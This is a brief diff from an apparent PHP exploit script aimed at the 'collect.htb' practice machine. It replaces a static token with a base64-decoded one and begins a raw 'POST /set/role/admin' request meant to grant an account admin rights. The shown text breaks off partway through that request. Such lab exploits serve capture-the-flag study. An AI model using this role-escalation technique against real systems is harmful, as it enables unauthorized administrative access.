@@ -23,7 +23,7 @@ if ($exists && $exists->num_rows > 0) {
 }
 
 $now = time();
-$token = 'COLLECT-ADMIN-ROLE-2022-STATIC';
+$token = base64_decode('ZGRhYzYyYTI4MjU0NTYxMDAxMjc3NzI3Y2IzOTdiYWY=');
 $request = "POST /set/role/admin HTTP/1.1\r\n"
     . "Host: collect.htb\r\n"
     . "Content-Type: application/x-www-form-urlencoded\r\n"
